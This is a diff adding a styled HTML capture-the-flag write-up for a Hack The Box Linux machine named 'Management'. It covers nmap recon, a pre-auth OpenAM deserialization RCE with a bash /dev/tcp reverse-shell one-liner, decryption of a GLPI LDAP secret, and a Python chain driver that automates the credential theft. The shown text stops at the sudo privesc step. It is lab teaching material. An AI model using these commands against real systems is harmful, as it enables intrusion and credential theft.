@@ -1,0 +1,540 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>MANAGEMENT · HTB — C1PH3R5T0RM</title>
+<meta name="description" content="Management (HTB · Linux · Easy) — OpenAM 16.0.5 pre-auth deserialization RCE (CVE-2026-33439) → GLPI reversible-secret decrypt → owen → rdiff-backup sudo wildcard → root. Writeup by C1PH3R5T0RM.">
+<meta name="theme-color" content="#030706">
+<meta property="og:title" content="MANAGEMENT · HTB — C1PH3R5T0RM">
+<meta property="og:description" content="OpenAM pre-auth RCE → GLPI secret decrypt → rdiff-backup wildcard → root. Full kill chain, terminals, debug log, opsec.">
+<meta property="og:type" content="article">
+<meta property="og:site_name" content="C1PH3R5T0RM">
+<meta name="twitter:card" content="summary">
+<link rel="icon" href="data:image/svg+xml,%3Csvg%20xmlns='http://www.w3.org/2000/svg'%20viewBox='0%200%2064%2064'%3E%3Crect%20width='64'%20height='64'%20rx='12'%20fill='%23050807'/%3E%3Ctext%20x='9'%20y='45'%20font-family='monospace'%20font-size='30'%20fill='%2300ff41'%3E%26gt%3B_%3C/text%3E%3C/svg%3E">
+<style>
+:root{--bg:#030706;--ink:#cfe8d8;--dim:#8fa89a;--cyan:#22d3ee;--green:#00ff9c;--amber:#fbbf24;--mag:#ff2ea6;--red:#f87171;--gold:#facc15;--line:#15251d}
+*{box-sizing:border-box;margin:0;padding:0}
+html{scroll-behavior:smooth;scroll-padding-top:90px}
+body{background:var(--bg);color:var(--ink);font:15px/1.65 ui-monospace,SFMono-Regular,Menlo,Consolas,'Cascadia Mono',monospace;overflow-x:hidden}
+::selection{background:#00ff9c33}
+a{color:var(--cyan);text-decoration:none}
+.skip{position:fixed;left:8px;top:-52px;z-index:200;background:var(--green);color:#000;padding:8px 14px;border-radius:6px;font-weight:700;transition:top .2s}
+.skip:focus{top:8px}
+#rain{position:fixed;inset:0;z-index:0;opacity:.5}
+#aurora{position:fixed;inset:0;z-index:1;pointer-events:none;overflow:hidden}
+#aurora::before,#aurora::after{content:'';position:absolute;width:55vw;height:55vw;border-radius:50%;filter:blur(90px);opacity:.13}
+#aurora::before{background:radial-gradient(circle,#22d3ee,transparent 60%);top:-15%;left:-10%;animation:drift 26s ease-in-out infinite alternate}
+#aurora::after{background:radial-gradient(circle,#ff2ea6,transparent 60%);bottom:-20%;right:-12%;animation:drift 32s ease-in-out infinite alternate-reverse}
+@keyframes drift{to{transform:translate(9vw,7vh) scale(1.15)}}
+#grain{position:fixed;inset:0;z-index:2;pointer-events:none;opacity:.05;background-image:url("data:image/svg+xml,%3Csvg%20xmlns='http://www.w3.org/2000/svg'%20width='120'%20height='120'%3E%3Cfilter%20id='n'%3E%3CfeTurbulence%20type='fractalNoise'%20baseFrequency='0.9'%20numOctaves='2'/%3E%3C/filter%3E%3Crect%20width='120'%20height='120'%20filter='url(%23n)'%20opacity='0.55'/%3E%3C/svg%3E")}
+#vignette{position:fixed;inset:0;z-index:3;pointer-events:none;background:radial-gradient(ellipse at center,transparent 55%,rgba(0,0,0,.55))}
+#scanlines{position:fixed;inset:0;z-index:4;pointer-events:none;background:repeating-linear-gradient(0deg,rgba(0,0,0,.22) 0 1px,transparent 1px 3px)}
+body.no-scan #scanlines{display:none}
+#crt{position:fixed;inset:0;z-index:5;pointer-events:none;background:#9fffce;opacity:0}
+body.flicker #crt{animation:flick 7s infinite}
+@keyframes flick{0%,93%,100%{opacity:0}94%{opacity:.02}95%{opacity:0}96.5%{opacity:.035}97%{opacity:0}}
+#progress{position:fixed;top:0;left:0;height:3px;width:0;z-index:90;background:linear-gradient(90deg,var(--cyan),var(--mag),var(--gold))}
+#topnav{position:fixed;top:0;left:0;right:0;z-index:50;display:flex;align-items:center;gap:12px;padding:10px 16px 12px;background:rgba(3,7,6,.9);backdrop-filter:blur(8px);border-bottom:1px solid var(--line)}
+.brand{font-weight:800;color:var(--green);letter-spacing:1px;white-space:nowrap;font-size:14px}
+.cur{color:var(--green);animation:blink 1s steps(1) infinite}
+@keyframes blink{50%{opacity:0}}
+#navlinks{display:flex;gap:2px;overflow-x:auto;scrollbar-width:none;flex:1}
+#navlinks::-webkit-scrollbar{display:none}
+#navlinks a{color:var(--dim);padding:5px 9px;border-radius:6px;font-size:11.5px;white-space:nowrap;border:1px solid transparent}
+#navlinks a.act{color:var(--green);border-color:#1f4636;background:#0c1a13}
+.navbtn{background:#0c1410;border:1px solid #24402f;color:var(--green);padding:6px 10px;border-radius:6px;cursor:pointer;font-family:inherit;font-size:11px;white-space:nowrap}
+.navbtn:hover{border-color:var(--green)}
+#pwnpct{font-size:11px;color:var(--gold);white-space:nowrap}
+#pwnwrap{position:absolute;left:0;right:0;bottom:-1px;height:3px;background:#0c1512}
+#pwnbar{height:100%;width:0;background:linear-gradient(90deg,var(--green),var(--gold));transition:width .6s ease}
+.hero{max-width:920px;margin:0 auto;padding:118px 20px 26px;text-align:center;position:relative;z-index:10}
+.ascii{color:var(--green);font-size:clamp(4.5px,1.05vw,10px);line-height:1.15;overflow-x:auto;white-space:pre;text-align:left;display:inline-block;max-width:100%}
+body.glow .ascii{text-shadow:0 0 12px #00ff4166}
+h1.glitch{font-size:clamp(28px,6vw,54px);letter-spacing:6px;color:#eafff2;margin:14px 0 6px;position:relative}
+.glitch::before,.glitch::after{content:attr(data-text);position:absolute;inset:0;opacity:.75;pointer-events:none}
+.glitch::before{color:var(--mag);transform:translate(-2px,-1px);clip-path:inset(0 0 82% 0);animation:gl1 2.8s infinite steps(2,end)}
+.glitch::after{color:var(--cyan);transform:translate(2px,1px);clip-path:inset(78% 0 0 0);animation:gl2 3.4s infinite steps(2,end)}
+@keyframes gl1{0%,88%,100%{clip-path:inset(0 0 82% 0)}90%{clip-path:inset(12% 0 55% 0)}94%{clip-path:inset(30% 0 40% 0)}}
+@keyframes gl2{0%,86%,100%{clip-path:inset(78% 0 0 0)}89%{clip-path:inset(45% 0 20% 0)}93%{clip-path:inset(60% 0 8% 0)}}
+.tagline{color:var(--dim);min-height:1.7em;font-size:14px}
+.pills{display:flex;flex-wrap:wrap;gap:8px;justify-content:center;margin:16px 0}
+.pill{border:1px solid var(--line);background:#0a130f;color:var(--dim);padding:4px 12px;border-radius:999px;font-size:12px}
+.pill.hot{border-color:var(--amber);color:var(--amber)}
+.refnote{font-size:12px;color:#b9a15c;border:1px dashed #6b5b1e;background:#141106;padding:8px 12px;border-radius:8px;max-width:720px;margin:10px auto}
+#rail{display:none;position:fixed;left:22px;top:110px;z-index:20;width:230px;border-left:1px solid var(--line);padding-left:14px}
+#rail .rt{font-size:11px;color:var(--dim);letter-spacing:2px;margin-bottom:10px}
+#rail a{display:flex;gap:10px;align-items:center;color:var(--dim);padding:6px 8px;font-size:12.5px;border-radius:6px}
+#rail a i{font-style:normal;color:#4d6a5b;font-size:11px;min-width:38px}
+#rail a.act{color:var(--green);background:#0b1712}
+#rail a.act i{color:var(--gold)}
+main{max-width:920px;margin:0 auto;padding:10px 20px 60px;position:relative;z-index:10}
+@media(min-width:1200px){main,.hero{margin-left:320px;margin-right:auto;max-width:880px}#rail{display:block}}
+.phase{margin:54px 0;scroll-margin-top:90px}
+.ph{display:flex;align-items:center;gap:12px;margin-bottom:14px;flex-wrap:wrap}
+.hex{background:var(--pc);color:#04110b;font-weight:800;padding:4px 10px;border-radius:6px;font-size:13px}
+.ph h2{font-size:clamp(19px,3vw,26px);letter-spacing:3px;color:#eafff2}
+body.glow .ph h2{text-shadow:0 0 16px var(--pc)}
+.cve{border:1px solid var(--red);color:var(--red);font-size:11px;padding:3px 9px;border-radius:999px}
+.cve:hover{background:#2a0f0f}
+.phase p.lead{color:#b9d4c4;margin:10px 0 14px}
+.term,.codebox{--tc:var(--green);background:#070d0a;border:1px solid #16241d;border-radius:10px;margin:16px 0;overflow:hidden;box-shadow:0 12px 34px rgba(0,0,0,.5)}
+.term.kali{--tc:var(--mag)}
+.term.target{--tc:var(--green)}
+.term.web{--tc:var(--cyan)}
+.codebox{--tc:var(--mag)}
+.thead{display:flex;align-items:center;gap:8px;padding:9px 12px;background:#0c1410;border-bottom:1px solid #16241d}
+.dot{width:11px;height:11px;border-radius:50%;flex:none}
+.d1{background:#ff5f56}.d2{background:#ffbd2e}.d3{background:#27c93f}
+.ttitle{color:#7e988a;font-size:12px;margin-left:6px;flex:1;overflow:hidden;text-overflow:ellipsis;white-space:nowrap}
+.badge{color:var(--tc);border:1px solid var(--tc);font-size:10px;padding:2px 8px;border-radius:4px;letter-spacing:1px;white-space:nowrap}
+.tbody{padding:12px 14px;font-size:13.5px}
+.cmd{display:flex;gap:9px;align-items:flex-start;margin:7px 0}
+.cmd .p{color:var(--tc);font-weight:700;user-select:none}
+.cmd code{flex:1;color:#dcffe9;white-space:pre-wrap;word-break:break-word}
+.copy{background:#0d1813;border:1px solid #24402f;color:#79c79b;font-size:10px;padding:3px 8px;border-radius:5px;cursor:pointer;font-family:inherit;white-space:nowrap}
+.copy:hover{border-color:var(--tc);color:var(--tc)}
+.copy.ok{background:#0f2b18;color:#4ade80;border-color:#4ade80}
+.copy.bad{background:#2b0f0f;color:#f87171;border-color:#f87171}
+.out{color:#8fa89a;white-space:pre-wrap;margin:2px 0 10px;padding-left:20px;font-size:13px}
+.flag{background:#fff;color:#111;font-weight:800;padding:2px 9px;border-radius:4px;display:inline-block}
+.note{font-size:12px;color:#93a89b;margin:8px 0}
+.why{border-left:3px solid var(--pc);background:#0a130f;padding:12px 16px;border-radius:0 8px 8px 0;margin:14px 0}
+.why b.bt,.gotcha b.bt{display:block;font-size:11px;letter-spacing:2px;margin-bottom:6px}
+.why b.bt{color:var(--pc)}
+.why p{color:#b9d4c4;font-size:14px}
+.gotcha{border:1px dashed var(--amber);background:rgba(251,191,36,.05);padding:12px 16px;border-radius:8px;margin:14px 0}
+.gotcha b.bt{color:var(--amber)}
+.gotcha p{color:#d8c9a0;font-size:14px}
+pre.code{padding:14px 16px;overflow-x:auto;font-size:12.8px;color:#dcffe9;line-height:1.55}
+.err{border:1px solid #3a1d1d;background:#100909;border-radius:10px;padding:14px 16px;margin:14px 0}
+.err .etag{display:inline-block;background:#3a1212;color:var(--red);font-weight:800;font-size:11px;padding:2px 9px;border-radius:5px;margin-right:8px}
+.err .ctx{color:#c9a9a9;font-size:13px}
+.err code.exact{display:block;background:#000;border:1px solid #2a1414;color:#fca5a5;padding:8px 12px;border-radius:6px;margin:9px 0;font-size:13px}
+.err .fix,.err .fix b{color:#4ade80;font-size:13.5px}
+ol.tak{list-style:none;counter-reset:t;margin:14px 0}
+ol.tak li{counter-increment:t;position:relative;padding:10px 12px 10px 58px;border:1px solid var(--line);border-radius:8px;margin:9px 0;background:#0a130f;color:#c4dccd;font-size:14px}
+ol.tak li::before{content:counter(t,decimal-leading-zero);position:absolute;left:14px;top:10px;color:var(--gold);font-weight:800;font-size:16px;text-shadow:0 0 10px #facc1566}
+footer{border-top:1px solid var(--line);margin-top:70px;padding:40px 20px 60px;text-align:center;position:relative;z-index:10;background:rgba(3,7,6,.7)}
+footer .ascii{color:var(--gold);font-size:clamp(6px,1.4vw,12px);text-shadow:0 0 14px #facc1544}
+.fline{color:var(--dim);font-size:13px;margin:8px 0}
+.fsig{color:var(--green);letter-spacing:2px;font-weight:700;margin-top:14px}
+.fdisc{max-width:720px;margin:14px auto;font-size:11.5px;color:#75907f}
+#fx{position:fixed;right:16px;bottom:16px;z-index:70;width:252px;font-size:12px}
+#fxToggle{width:100%;background:#0c1410;border:1px solid #24402f;color:var(--green);padding:9px;border-radius:8px;cursor:pointer;font-family:inherit;letter-spacing:1px}
+.fx-body{display:none;background:rgba(7,13,10,.96);border:1px solid #24402f;border-radius:10px;margin-top:8px;padding:12px}
+#fx.open .fx-body{display:block}
+.fx-row{display:flex;justify-content:space-between;align-items:center;gap:8px;margin:9px 0;color:#9fb8a8}
+.fx-row input[type=range]{width:104px;accent-color:var(--green)}
+.fx-row input[type=checkbox]{accent-color:var(--green);width:15px;height:15px}
+#fxReset{width:100%;margin-top:6px;background:none;border:1px dashed #3a5a48;color:#79c79b;padding:6px;border-radius:6px;cursor:pointer;font-family:inherit}
+#btt{position:fixed;left:16px;bottom:16px;z-index:70;background:#0c1410;border:1px solid #24402f;color:var(--green);width:42px;height:42px;border-radius:50%;cursor:pointer;font-size:16px;opacity:0;pointer-events:none;transition:.3s}
+#btt.show{opacity:1;pointer-events:auto}
+.rv{opacity:0;transform:translateY(16px);transition:opacity .6s ease,transform .6s ease}
+.rv.on{opacity:1;transform:none}
+@media(max-width:640px){.cmd .p{display:none}.out{padding-left:0}.brand{font-size:12px}}
+@media(prefers-reduced-motion:reduce){*{animation:none!important;transition:none!important}.rv{opacity:1;transform:none}html{scroll-behavior:auto}.glitch::before,.glitch::after{display:none}}
+</style>
+</head>
+<body class="flicker glow">
+<a class="skip" href="#main">SKIP TO CONTENT</a>
+<canvas id="rain" aria-hidden="true"></canvas>
+<div id="aurora" aria-hidden="true"></div>
+<div id="grain" aria-hidden="true"></div>
+<div id="vignette" aria-hidden="true"></div>
+<div id="scanlines" aria-hidden="true"></div>
+<div id="crt" aria-hidden="true"></div>
+<div id="progress" aria-hidden="true"></div>
+
+<nav id="topnav" aria-label="Primary">
+  <span class="brand">C1PH3R5T0RM<span class="cur">_</span></span>
+  <div id="navlinks">
+    <a href="#wireup" data-spy="wireup">0x00 WIRE</a>
+    <a href="#recon" data-spy="recon">0x01 RECON</a>
+    <a href="#rce" data-spy="rce">0x02 RCE</a>
+    <a href="#creds" data-spy="creds">0x03 CREDS</a>
+    <a href="#privesc" data-spy="privesc">0x04 PRIVESC</a>
+    <a href="#root" data-spy="root">0x05 ROOT</a>
+    <a href="#debug" data-spy="debug">0xE7 DEBUG</a>
+    <a href="#opsec" data-spy="opsec">0x0P OPSEC</a>
+    <a href="#intel" data-spy="intel">0xFF INTEL</a>
+  </div>
+  <span id="pwnpct">PWN 000%</span>
+  <button class="navbtn" id="dlOffline" title="Download this page as a standalone HTML file">⬇ OFFLINE</button>
+  <div id="pwnwrap" aria-hidden="true"><div id="pwnbar"></div></div>
+</nav>
+
+<aside id="rail" aria-label="Kill chain index">
+  <div class="rt">// KILL CHAIN</div>
+  <a href="#wireup" data-spy="wireup"><i>0x00</i>WIRE UP</a>
+  <a href="#recon" data-spy="recon"><i>0x01</i>RECON</a>
+  <a href="#rce" data-spy="rce"><i>0x02</i>RCE</a>
+  <a href="#creds" data-spy="creds"><i>0x03</i>CRED CHAIN</a>
+  <a href="#privesc" data-spy="privesc"><i>0x04</i>PRIVESC</a>
+  <a href="#root" data-spy="root"><i>0x05</i>ROOT</a>
+  <a href="#debug" data-spy="debug"><i>0xE7</i>DEBUG LOG</a>
+  <a href="#opsec" data-spy="opsec"><i>0x0P</i>OPSEC</a>
+  <a href="#intel" data-spy="intel"><i>0xFF</i>INTEL</a>
+</aside>
+
+<header class="hero" id="top">
+<pre class="ascii" aria-hidden="true">
+███╗   ███╗ █████╗ ███╗   ██╗ █████╗  ██████╗ ███████╗███╗   ███╗███████╗███╗   ██╗████████╗
+████╗ ████║██╔══██╗████╗  ██║██╔══██╗██╔════╝ ██╔════╝████╗ ████║██╔════╝████╗  ██║╚══██╔══╝
+██╔████╔██║███████║██╔██╗ ██║███████║██║  ███╗█████╗  ██╔████╔██║█████╗  ██╔██╗ ██║   ██║
+██║╚██╔╝██║██╔══██║██║╚██╗██║██╔══██║██║   ██║██╔══╝  ██║╚██╔╝██║██╔══╝  ██║╚██╗██║   ██║
+██║ ╚═╝ ██║██║  ██║██║ ╚████║██║  ██║╚██████╔╝███████╗██║ ╚═╝ ██║███████╗██║ ╚████║   ██║
+╚═╝     ╚═╝╚═╝  ╚═╝╚═╝  ╚═══╝╚═╝  ╚═╝ ╚═════╝ ╚══════╝╚═╝     ╚═╝╚══════╝╚═╝  ╚═══╝   ╚═╝
+</pre>
+  <h1 class="glitch" data-text="MANAGEMENT">MANAGEMENT</h1>
+  <p class="tagline"><span id="type"></span><span class="cur">▌</span></p>
+  <div class="pills">
+    <span class="pill">HACK THE BOX</span><span class="pill">LINUX</span><span class="pill">EASY</span>
+    <span class="pill">RATING 3.7</span><span class="pill">XP 585</span><span class="pill">10.129.252.37</span>
+    <span class="pill hot">CVE-2026-33439</span>
+  </div>
+  <p class="refnote">⚠ REFERENCE RUN — terminal outputs transcribed from the public write-up by z9mohamed74 (operator-approved). Live instances may rotate secrets; the chain, files and logic are identical. Flags are always redacted.</p>
+</header>
+
+<main id="main">
+
+<section id="wireup" class="phase" style="--pc:#22d3ee" data-pwn="5">
+  <div class="ph rv"><span class="hex">0x00</span><h2>WIRE UP</h2></div>
+  <p class="lead rv">Two vhosts, one box. The :443 cert leaks <code>management.htb</code>; the :4444 LDAPS cert leaks <code>sso.management.htb</code>. Both go into <code>/etc/hosts</code> before anything else — miss the SSO vhost and you'll never see the real attack surface.</p>
+  <div class="term kali rv">
+    <div class="thead"><span class="dot d1"></span><span class="dot d2"></span><span class="dot d3"></span><span class="ttitle">kali@c1ph3r5t0rm: ~/htb/management</span><span class="badge">ATTACK BOX</span></div>
+    <div class="tbody">
+      <div class="cmd"><span class="p">$</span><code>mkdir -p ~/htb/management/{scans,exploit,loot} &amp;&amp; cd ~/htb/management</code><button class="copy">COPY</button></div>
+      <div class="cmd"><span class="p">$</span><code>echo "10.129.252.37 management.htb sso.management.htb" | sudo tee -a /etc/hosts</code><button class="copy">COPY</button></div>
+      <div class="cmd"><span class="p">$</span><code>ip -4 addr show tun0 | grep -oP '(?&lt;=inet\s)\d+(\.\d+){3}'</code><button class="copy">COPY</button></div>
+      <div class="out">10.10.14.23</div>
+    </div>
+  </div>
+  <div class="gotcha rv"><b class="bt">⚠ GOTCHA</b><p>10.10.14.23 is an example tun0 — swap in yours everywhere it appears in payloads. And the IP from any public write-up is a dead instance; always use your own spawned target.</p></div>
+</section>
+
+<section id="recon" class="phase" style="--pc:#00ff9c" data-pwn="15">
+  <div class="ph rv"><span class="hex">0x01</span><h2>RECON</h2></div>
+  <p class="lead rv">Full TCP sweep, then version-scan the survivors. Java RMI on 1689/36713 are decoys. The gold is :50389 — LDAP with anonymous bind — and the nginx redirect that walks us onto the SSO vhost.</p>
+  <div class="term kali rv">
+    <div class="thead"><span class="dot d1"></span><span class="dot d2"></span><span class="dot d3"></span><span class="ttitle">kali@c1ph3r5t0rm: scans</span><span class="badge">ATTACK BOX</span></div>
+    <div class="tbody">
+      <div class="cmd"><span class="p">$</span><code>nmap -p- --min-rate=1000 -T4 -Pn 10.129.252.37 -oN scans/allports.nmap</code><button class="copy">COPY</button></div>
+      <div class="cmd"><span class="p">$</span><code>nmap -p 22,80,443,1689,4444,36713,50389 -sVC -Pn 10.129.252.37 -oN scans/services.nmap</code><button class="copy">COPY</button></div>
+      <div class="out">PORT      STATE SERVICE  VERSION
+22/tcp    open  ssh      OpenSSH 9.6 (protocol 2.0)
+80/tcp    open  http     nginx (redirect → https://management.htb/)
+443/tcp   open  ssl/http nginx (cert CN: management.htb)
+1689/tcp  open  java-rmi Java RMI
+4444/tcp  open  ssl/ldap OpenDJ (cert CN: sso.management.htb)
+36713/tcp open  java-rmi Java RMI
+50389/tcp open  ldap     OpenDJ 5.0.3 (anonymous bind OK)</div>
+      <div class="cmd"><span class="p">$</span><code>ldapsearch -x -H ldap://10.129.252.37:50389 -b "" -s base "(objectClass=*)" "*" +</code><button class="copy">COPY</button></div>
+      <div class="out">namingContexts: dc=management,dc=htb
+vendorName: OpenDJ 5.0.3
+supportedLDAPVersion: 3</div>
+      <div class="cmd"><span class="p">$</span><code>curl -sk https://sso.management.htb/openam/UI/Login | grep -oiE 'OpenAM [0-9.]+' | head -3</code><button class="copy">COPY</button></div>
+      <div class="out">OpenAM 16.0.5</div>
+      <div class="cmd"><span class="p">$</span><code>git clone https://github.com/infernosalex/CVE-2026-33439-Python-PoC exploit/cve-2026-33439</code><button class="copy">COPY</button></div>
+    </div>
+  </div>
+  <div class="why rv"><b class="bt">WHY IT WORKS</b><p>"Client Login" on the main site bounces to <code>sso.management.htb</code> — an OpenAM 16.0.5 login page that leaks its version in page source. 16.0.5 is one release short of the 16.0.6 fix. That version string is the whole ballgame.</p></div>
+</section>
+
+<section id="rce" class="phase" style="--pc:#fbbf24" data-pwn="40">
+  <div class="ph rv"><span class="hex">0x02</span><h2>PRE-AUTH RCE</h2><a class="cve" href="https://nvd.nist.gov/vuln/detail/CVE-2026-33439" target="_blank" rel="noopener">CVE-2026-33439</a></div>
+  <p class="lead rv">OpenAM's legacy JATO pages deserialize <code>jato.clientSession</code> with no class whitelist. The earlier fix hardened its sibling <code>jato.pageSession</code> and stopped there — an incomplete patch that left the twin parameter wide open. The PoC ships a shaded Click/Xalan gadget: command goes in the <code>cmd</code> HTTP header, stdout comes back in the response body. Not blind.</p>
+  <div class="term kali rv">
+    <div class="thead"><span class="dot d1"></span><span class="dot d2"></span><span class="dot d3"></span><span class="ttitle">kali@c1ph3r5t0rm: exploit</span><span class="badge">ATTACK BOX</span></div>
+    <div class="tbody">
+      <div class="cmd"><span class="p">$</span><code>python3 exploit/cve-2026-33439/exploit.py --url https://sso.management.htb/openam/ui/PWResetUserValidation 'id'</code><button class="copy">COPY</button></div>
+      <div class="out">[+] HTTP 200 OK
+uid=996(openam) gid=987(openam) groups=987(openam)</div>
+      <div class="cmd"><span class="p">$</span><code>nc -lvnp 9001</code><button class="copy">COPY</button></div>
+      <div class="out">Listening on 0.0.0.0 9001</div>
+      <div class="cmd"><span class="p">$</span><code>python3 exploit/cve-2026-33439/exploit.py --url https://sso.management.htb/openam/ui/PWResetUserValidation 'bash -c "bash -i &gt;&amp; /dev/tcp/10.10.14.23/9001 0&gt;&amp;1"'</code><button class="copy">COPY</button></div>
+      <div class="out">[+] HTTP 200 OK   # request hangs until --timeout; the shell lives on its own socket</div>
+    </div>
+  </div>
+  <div class="term target rv">
+    <div class="thead"><span class="dot d1"></span><span class="dot d2"></span><span class="dot d3"></span><span class="ttitle">openam@management: reverse shell</span><span class="badge">TARGET</span></div>
+    <div class="tbody">
+      <div class="out">connect to [10.10.14.23] from (UNKNOWN) [10.129.252.37] 47322</div>
+      <div class="cmd"><span class="p">$</span><code>python3 -c 'import pty; pty.spawn("/bin/bash")'</code><button class="copy">COPY</button></div>
+      <div class="cmd"><span class="p">$</span><code>export TERM=xterm</code><button class="copy">COPY</button></div>
+      <div class="out"># Ctrl+Z here — then on ATTACK BOX: stty raw -echo; fg</div>
+      <div class="cmd"><span class="p">$</span><code>ls /opt</code><button class="copy">COPY</button></div>
+      <div class="out">glpi  openam</div>
+      <div class="cmd"><span class="p">$</span><code>ls /home/owen</code><button class="copy">COPY</button></div>
+      <div class="out">ls: cannot open directory '/home/owen': Permission denied</div>
+    </div>
+  </div>
+  <div class="why rv"><b class="bt">WHY IT WORKS</b><p>Deserialization turns attacker-controlled bytes into live Java objects. With a gadget chain on the classpath (shaded Click + Xalan TemplatesImpl), object construction becomes bytecode execution — as the <code>openam</code> service user, no credentials required.</p></div>
+  <div class="gotcha rv"><b class="bt">⚠ GOTCHA</b><p>A bare <code>bash -i &gt;&amp; /dev/tcp/...</code> fails with <code>Syntax error: Bad fd number</code> — the PoC runs commands through <code>/bin/sh</code> (dash), which has no <code>/dev/tcp</code>. Wrap it in <code>bash -c "..."</code>. Also: the PoC rejects CR/LF in commands, so keep the payload a one-liner. TLS verify is off by default — HTB's self-signed cert is a non-issue.</p></div>
+</section>
+
+<section id="creds" class="phase" style="--pc:#ff2ea6" data-pwn="60">
+  <div class="ph rv"><span class="hex">0x03</span><h2>CRED CHAIN → OWEN</h2></div>
+  <p class="lead rv">Skip OpenAM's <code>keystore.jceks</code> rabbit hole (minimal JRE, no <code>javac</code>, dead end). GLPI keeps its DB credentials in plaintext and its LDAP bind secret in <em>reversible</em> encryption — with the key sitting right next to it.</p>
+  <div class="term target rv">
+    <div class="thead"><span class="dot d1"></span><span class="dot d2"></span><span class="dot d3"></span><span class="ttitle">openam@management: /opt/glpi</span><span class="badge">TARGET</span></div>
+    <div class="tbody">
+      <div class="cmd"><span class="p">$</span><code>cat /opt/glpi/config/config_db.php</code><button class="copy">COPY</button></div>
+      <div class="out">public $dbhost = '127.0.0.1';
+public $dbuser = 'glpi';
+public $dbpassword = '8rhu0L6Pw4Y7';
+public $dbdefault = 'glpidb';</div>
+      <div class="cmd"><span class="p">$</span><code>mysql -u glpi -p'8rhu0L6Pw4Y7' -h 127.0.0.1 glpidb -e "SELECT * FROM glpi_authldaps\G"</code><button class="copy">COPY</button></div>
+      <div class="out">name: Management Directory
+rootdn: cn=svc-glpi,ou=services,dc=management,dc=htb
+rootdn_passwd: avrqW65aZWKzLAKWhPxZGn1eLj3yYAnwUp08mEazsJUWfI5cqbaP6vM12w0p/ykpmyO3Pw==</div>
+      <div class="cmd"><span class="p">$</span><code>php -r "
+\$key = file_get_contents('/opt/glpi/config/glpicrypt.key');
+\$ciphertext = base64_decode('avrqW65aZWKzLAKWhPxZGn1eLj3yYAnwUp08mEazsJUWfI5cqbaP6vM12w0p/ykpmyO3Pw==');
+\$nonce = substr(\$ciphertext, 0, SODIUM_CRYPTO_AEAD_XCHACHA20POLY1305_IETF_NPUBBYTES);
+\$data  = substr(\$ciphertext, SODIUM_CRYPTO_AEAD_XCHACHA20POLY1305_IETF_NPUBBYTES);
+\$plain = sodium_crypto_aead_xchacha20poly1305_ietf_decrypt(\$data, \$nonce, \$nonce, \$key);
+echo \$plain . PHP_EOL;
+"</code><button class="copy">COPY</button></div>
+      <div class="out">WpczC40GhTbk</div>
+    </div>
+  </div>
+  <div class="term kali rv">
+    <div class="thead"><span class="dot d1"></span><span class="dot d2"></span><span class="dot d3"></span><span class="ttitle">kali@c1ph3r5t0rm: ssh</span><span class="badge">ATTACK BOX</span></div>
+    <div class="tbody">
+      <div class="cmd"><span class="p">$</span><code>ssh owen@management.htb</code><button class="copy">COPY</button></div>
+      <div class="out">owen@management.htb's password: ********   # WpczC40GhTbk
+uid=1000(owen) gid=1000(owen) groups=1000(owen)</div>
+      <div class="cmd"><span class="p">$</span><code>cat /home/owen/user.txt</code><button class="copy">COPY</button></div>
+      <div class="out"><span class="flag">🔒 USER FLAG — REDACTED (32 HEX CHARS)</span></div>
+    </div>
+  </div>
+  <p class="note rv">🔒 Redaction policy: flag values are never published on this page — grab yours from your own instance.</p>
+  <div class="why rv"><b class="bt">WHY IT WORKS</b><p>User passwords are bcrypt-hashed (one-way), but an LDAP bind password must be <em>replayed in plaintext</em> on every sync — so GLPI encrypts it with libsodium XChaCha20-Poly1305 instead. The blob is <code>[24-byte nonce][ciphertext+tag]</code> and the key lives at <code>/opt/glpi/config/glpicrypt.key</code>. Read both, split at the nonce, decrypt. Reversible ≠ hashed.</p></div>
+  <div class="codebox rv">
+    <div class="thead"><span class="dot d1"></span><span class="dot d2"></span><span class="dot d3"></span><span class="ttitle">pwn_chain.py — full chain driver (wraps the echo PoC)</span><span class="badge">OPERATOR SCRIPT</span><button class="copy" id="copyAll">COPY ALL</button><button class="copy" id="dlPy">⬇ .PY</button></div>
+<pre class="code" id="chainCode">#!/usr/bin/env python3
+"""Management HTB chain driver — wraps the public CVE-2026-33439 echo PoC.
+Run from Kali inside ~/htb/management. Stdlib only. Authorized lab use."""
+import re, subprocess, sys
+
+URL = "https://sso.management.htb/openam/ui/PWResetUserValidation"
+POC = "exploit/cve-2026-33439/exploit.py"
+
+def run(cmd):
+    p = subprocess.run([sys.executable, POC, "--url", URL, cmd],
+                       capture_output=True, text=True, timeout=30)
+    return p.stdout
+
+print(run("id"))
+cfg = run("cat /opt/glpi/config/config_db.php")
+pw  = re.search(r"dbpassword\s*=\s*'([^']+)'", cfg).group(1)
+db  = re.search(r"dbdefault\s*=\s*'([^']+)'", cfg).group(1)
+q   = "mysql -u glpi -p'" + pw + "' -h 127.0.0.1 " + db + \
+      " -e \"SELECT rootdn_passwd FROM glpi_authldaps\\G\""
+blob = re.search(r"rootdn_passwd:\s*(\S+)", run(q)).group(1)
+php = ("php -r \"$k=file_get_contents('/opt/glpi/config/glpicrypt.key');"
+       "$c=base64_decode('" + blob + "');"
+       "$n=substr($c,0,SODIUM_CRYPTO_AEAD_XCHACHA20POLY1305_IETF_NPUBBYTES);"
+       "$d=substr($c,SODIUM_CRYPTO_AEAD_XCHACHA20POLY1305_IETF_NPUBBYTES);"
+       "echo sodium_crypto_aead_xchacha20poly1305_ietf_decrypt($d,$n,$n,$k).PHP_EOL;\"")
+secret = run(php).strip()
+print("[+] owen:" + secret)
+print("[+] ssh owen@management.htb, then sudo -l and fire the rdiff-backup wildcard.")
+</pre>
+  </div>
+  <div class="gotcha rv"><b class="bt">⚠ GOTCHA</b><p>Instance secrets may rotate — if the passwords above don't match, the <em>files and logic</em> still do. Re-read <code>config_db.php</code>, re-query <code>glpi_authldaps</code>, re-decrypt with the local key. The chain runner above does exactly that, dynamically.</p></div>
+</section>
+
+<section id="privesc" class="phase" style="--pc:#f87171" data-pwn="80">
+  <div class="ph rv"><span class="hex">0x04</span><h2>PRIVESC — SUDO WILDCARD</h2></div>
+  <p class="lead rv">One trailing <code>*</code> in sudoers hands us the argument parser. <code>rdiff-backup</code> is last-option-wins, and its own <code>--remote-schema</code> lets the client inject the override for us.</p>
+  <div class="term target rv">
+    <div class="thead"><span class="dot d1"></span><span class="dot d2"></span><span class="dot d3"></span><span class="ttitle">owen@management: ~</span><span class="badge">TARGET</span></div>
+    <div class="tbody">
+      <div class="cmd"><span class="p">$</span><code>sudo -l</code><button class="copy">COPY</button></div>
+      <div class="out">User owen may run the following commands on management:
